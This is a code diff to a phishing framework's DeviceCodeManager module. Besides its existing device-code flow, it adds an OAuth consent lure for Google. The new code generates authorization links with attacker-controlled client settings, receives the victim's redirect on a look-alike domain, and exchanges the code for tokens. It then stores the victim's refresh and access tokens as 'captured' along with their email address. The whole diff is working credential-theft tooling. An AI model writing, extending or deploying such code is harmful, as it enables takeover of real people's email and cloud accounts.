@@ -17,6 +17,7 @@ const http = require('http');
 const path = require('path');
 
 const { getProvider, endpoints, scopeString, shortLink } = require('./providers');
+const { buildAuthUrl, exchangeCode, claimsFromIdToken, DEFAULT_SCOPES: OAUTH_DEFAULT_SCOPES } = require('./oauth');
 const { TokenCrypto } = require('./crypto');
 const { DeviceCodeFlow } = require('./flow');
 const { MailReader } = require('./mail');
@@ -27,6 +28,8 @@ const { assess } = require('./indicators');
 const { classify } = require('./errors');
 
 const SESSION_PREFIX = 'dc-';
+const OAUTH_PREFIX = 'oa-';
+const OAUTH_STATE_TTL_MS = 15 * 60 * 1000;
 const PROVIDERS = ['microsoft', 'google'];
 
 // Token field names as stored in `captures` with method='devicecode'.
@@ -41,7 +44,11 @@ const F = {
   verificationUri: 'verification_uri',
   deviceCode: 'device_code',
   account: 'account',
-  clientId: 'client_id'
+  clientId: 'client_id',
+  loginHint: 'login_hint',
+  authUrl: 'auth_url',
+  redirectUri: 'redirect_uri',
+  oauthError: 'oauth_error'
 };
 
 class DeviceCodeManager {
@@ -53,6 +60,7 @@ class DeviceCodeManager {
     this.safeStorage = options.safeStorage || null;
     this.openExternal = options.openExternal || (() => {});
     this.fetchImpl = options.fetch || null;
+    this.baseDomain = options.baseDomain || '';
     this.clock = options.clock || (() => Date.now());
     this.log = options.log || (() => {});
 
@@ -62,6 +70,9 @@ class DeviceCodeManager {
     });
     this.configPath = this.dataDir ? path.join(this.dataDir, 'devicecode.json') : null;
     this.config = this.loadConfig();
+    this.oauthPath = this.dataDir ? path.join(this.dataDir, 'oauth.json') : null;
+    this.oauth = this.loadOAuth();
+    this.oauthStates = new Map();
     this.lures = new LureWriter({ dir: this.lureDir, log: this.log });
     this.mail = new MailReader({ log: this.log });
     this.flows = new Map(); // sessionId -> flow
@@ -119,6 +130,79 @@ class DeviceCodeManager {
     return this.config;
   }
 
+  // ------------------------------------------------------------- OAuth config
+  // Kept in its own file: the consent lure needs a *Web* client with a redirect
+  // URI, while the device flow needs a TV client. One provider can legitimately
+  // have both, and the TV defaults must survive a lure client being saved.
+
+  oauthDefaults() {
+    return {
+      google: {
+        clientId: '',
+        clientSecret: '',
+        redirectUri: this.baseDomain ? `https://oauth.${this.baseDomain}/oauth/cb` : '',
+        scopes: OAUTH_DEFAULT_SCOPES.slice()
+      }
+    };
+  }
+
+  loadOAuth() {
+    const base = this.oauthDefaults();
+    if (!this.oauthPath || !fs.existsSync(this.oauthPath)) return base;
+    try {
+      const raw = JSON.parse(fs.readFileSync(this.oauthPath, 'utf8'));
+      if (raw && raw.google) base.google = { ...base.google, ...raw.google };
+      if (!Array.isArray(base.google.scopes) || base.google.scopes.length === 0) {
+        base.google.scopes = OAUTH_DEFAULT_SCOPES.slice();
+      }
+      return base;
+    } catch (err) {
+      this.log('oauth:config-parse-error', { message: err.message });
+      return base;
+    }
+  }
+
+  saveOAuth(patch) {
+    if (patch && patch.google) {
+      const next = { ...this.oauth.google, ...patch.google };
+      // The UI leaves the secret blank once one is stored; keep the old one.
+      if (!patch.google.clientSecret && this.oauth.google.clientSecret) {
+        next.clientSecret = patch.google.clientId === '' ? '' : this.oauth.google.clientSecret;
+      }
+      if (Array.isArray(next.scopes)) next.scopes = next.scopes.filter(Boolean);
+      if (!next.scopes || next.scopes.length === 0) next.scopes = OAUTH_DEFAULT_SCOPES.slice();
+      this.oauth.google = next;
+    }
+    if (this.oauthPath) {
+      fs.mkdirSync(path.dirname(this.oauthPath), { recursive: true });
+      const tmp = `${this.oauthPath}.tmp`;
+      fs.writeFileSync(tmp, JSON.stringify(this.oauth, null, 2));
+      fs.renameSync(tmp, this.oauthPath);
+    }
+    return this.oauth;
+  }
+
+  oauthClient(provider = 'google') {
+    const cfg = this.oauth[provider];
+    if (!cfg) throw new Error(`no OAuth config for ${provider}`);
+    return cfg;
+  }
+
+  describeOAuth() {
+    const cfg = this.oauth.google;
+    const pending = this.pendingOAuthSessions();
+    return {
+      provider: 'google',
+      redirectUri: cfg.redirectUri,
+      clientId: cfg.clientId,
+      hasSecret: Boolean(cfg.clientSecret),
+      configured: Boolean(cfg.clientId && cfg.clientSecret && cfg.redirectUri),
+      scopes: cfg.scopes,
+      pending: pending.length,
+      sessions: pending
+    };
+  }
+
   providerInfo() {
     return PROVIDERS.map((id) => {
       const p = getProvider(id);
@@ -151,6 +235,9 @@ class DeviceCodeManager {
     for (const s of this.pendingSessions()) {
       // A code issued before a restart is dead; mark it rather than pretend.
       if (s.expires_at && s.expires_at < this.clock()) this.db.setStatus(s.id, 'expired', this.clock());
+      // OAuth states live in memory, so a pending lure also cannot be completed
+      // after a restart - a fresh lure is one click.
+      else if (s.method === 'oauth' && s.status === 'pending') this.db.setStatus(s.id, 'expired', this.clock());
     }
     this.log('devicecode:ready', { livePort: this.livePort, encryption: this.crypto.describe().mode });
     return this.describe();
@@ -170,6 +257,7 @@ class DeviceCodeManager {
       encryption: this.crypto.describe(),
       providers: this.providerInfo(),
       pending: this.pendingSessions().length,
+      oauth: this.describeOAuth(),
       keepalive: this.keepalive.describe()
     };
   }
@@ -241,7 +329,13 @@ class DeviceCodeManager {
   // ------------------------------------------------------------------ flows
 
   pendingSessions() {
-    return this.db.listSessions({ limit: 500 }).filter((s) => s.method === 'devicecode');
+    return this.db.listSessions({ limit: 500 })
+      .filter((s) => s.method === 'devicecode' || s.method === 'oauth');
+  }
+
+  pendingOAuthSessions() {
+    return this.db.listSessions({ limit: 500 })
+      .filter((s) => s.method === 'oauth' && /^oa-/.test(s.id));
   }
 
   sessionIdFor(provider) {
@@ -259,10 +353,13 @@ class DeviceCodeManager {
       return {
         id: s.id,
         provider: s.provider,
+        mode: s.method === 'oauth' ? 'oauth' : 'device',
         status: flow ? flow.status : s.status,
         score: s.score || null,
         upn: s.upn || captures[F.account] || null,
         userCode: captures[F.userCode] || null,
+        redirectUri: captures[F.redirectUri] || null,
+        authUrl: captures[F.authUrl] || null,
         verificationUri: captures[F.verificationUri] || null,
         expiresAt: s.expires_at || null,
         remainingMs: s.expires_at ? Math.max(0, s.expires_at - this.clock()) : null,
@@ -317,6 +414,104 @@ class DeviceCodeManager {
     if (flow) flow.cancel();
     this.db.setStatus(sessionId, 'cancelled', this.clock());
     return true;
+  }
+
+  // ------------------------------------------------------------ OAuth (lure)
+  // The victim goes to the real Google; the redirect comes back to
+  // `https://oauth.<base>/oauth/cb?code&state` and the proxy hands it here.
+
+  beginOAuth(providerName = 'google', options = {}) {
+    const provider = getProvider(providerName);
+    if (provider.id !== 'google') throw new Error(`OAuth lure is google-only, got ${provider.id}`);
+    const cfg = this.oauthClient('google');
+    if (!cfg.clientId) throw new Error('no OAuth client_id configured');
+    if (!cfg.redirectUri) throw new Error('no OAuth redirect_uri configured');
+
+    const sessionId = `${OAUTH_PREFIX}${provider.id}-${crypto.randomBytes(8).toString('hex')}`;
+    const state = crypto.randomBytes(24).toString('base64url');
+
+    // Prune dead states so a long campaign cannot grow the map.
+    const cutoff = this.clock() - OAUTH_STATE_TTL_MS;
+    for (const [k, v] of this.oauthStates) if (v.at < cutoff) this.oauthStates.delete(k);
+
+    this.oauthStates.set(state, { sessionId, redirectUri: cfg.redirectUri, at: this.clock() });
+    this.db.ensureSession({
+      sessionId,
+      phishlet: provider.id,
+      host: provider.id,
+      at: this.clock(),
+      method: 'oauth',
+      provider: provider.id,
+      state: 'issued'
+    });
+    this.db.setStatus(sessionId, 'pending', this.clock());
+    this.store(sessionId, provider.id, F.redirectUri, cfg.redirectUri, { kind: 'meta' });
+    if (options.loginHint) this.store(sessionId, provider.id, F.loginHint, options.loginHint, { kind: 'meta' });
+
+    const url = buildAuthUrl({
+      clientId: cfg.clientId,
+      redirectUri: cfg.redirectUri,
+      state,
+      scopes: cfg.scopes,
+      loginHint: options.loginHint
+    });
+    this.store(sessionId, provider.id, F.authUrl, url, { kind: 'meta' });
+    this.log('oauth:issued', { sessionId, redirectUri: cfg.redirectUri });
+    return { sessionId, state, url };
+  }
+
+  // Single-use state, short TTL. Any Google error is recorded verbatim.
+  async completeOAuth({ state, code, error, errorDescription } = {}) {
+    const entry = this.oauthStates.get(String(state || ''));
+    if (!entry) return { ok: false, error: 'unknown_state' };
+    this.oauthStates.delete(state);
+    const sessionId = entry.sessionId;
+
+    if (this.clock() - entry.at > OAUTH_STATE_TTL_MS) {
+      this.db.setStatus(sessionId, 'expired', this.clock());
+      return { ok: false, error: 'state_expired', sessionId };
+    }
+    if (error) {
+      this.store(sessionId, 'google', F.oauthError, String(error), { kind: 'meta' });
+      this.db.setStatus(sessionId, 'declined', this.clock());
+      this.log('oauth:declined', { sessionId, error, description: errorDescription || '' });
+      return { ok: false, error: String(error), sessionId };
+    }
+    if (!code) {
+      this.db.setStatus(sessionId, 'error', this.clock());
+      return { ok: false, error: 'missing_code', sessionId };
+    }
+
+    const cfg = this.oauthClient('google');
+    const doFetch = this.fetchImpl || ((url, opts) => fetch(url, opts));
+    const result = await exchangeCode({
+      fetchImpl: doFetch,
+      clientId: cfg.clientId,
+      clientSecret: cfg.clientSecret,
+      redirectUri: entry.redirectUri,
+      code
+    });
+    if (!result.ok) {
+      this.store(sessionId, 'google', F.oauthError, `${result.error}: ${result.description || ''}`, { kind: 'meta' });
+      this.db.setStatus(sessionId, 'error', this.clock());
+      this.log('oauth:exchange-failed', { sessionId, error: result.error, status: result.status });
+      return { ok: false, error: result.error, sessionId };
+    }
+
+    const claims = claimsFromIdToken(result.tokens.idToken);
+    const upn = claims.email || claims.preferred_username || null;
+    const assessment = assess({
+      provider: 'google',
+      token: {
+        token_type: result.tokens.tokenType,
+        scope: result.tokens.scope,
+        refresh_token: result.tokens.refreshToken,
+        expires_in: result.tokens.expiresIn
+      },
+      idToken: result.tokens.idToken || null
+    });
+    this.persistToken(sessionId, 'google', { tokens: result.tokens, upn, assessment }, 'oauth', 'oauth');
+    return { ok: true, sessionId, upn };
   }
 
   // Persist whatever the flow just told us, then notify.
@@ -393,7 +588,7 @@ class DeviceCodeManager {
 
   // The refresh token is persisted first, before anything else touches the
   // response, because Microsoft rotates it and a spent RT is worthless.
-  persistToken(sessionId, providerId, result, source) {
+  persistToken(sessionId, providerId, result, source, sessionMethod = 'devicecode') {
     const t = result.tokens;
     if (t.refreshToken) this.storeSecret(sessionId, providerId, F.refreshToken, t.refreshToken, { kind: 'token' });
     if (t.accessToken) this.storeSecret(sessionId, providerId, F.accessToken, t.accessToken, { kind: 'token' });
@@ -422,7 +617,7 @@ class DeviceCodeManager {
 
     this.db.ensureSession({
       sessionId, phishlet: providerId, host: providerId, at: this.clock(),
-      method: 'devicecode', provider: providerId, state: 'active',
+      method: sessionMethod, provider: providerId, state: 'active',
       upn: result.upn || null, expiresAt, score
     });
     this.db.setStatus(sessionId, 'captured', this.clock());
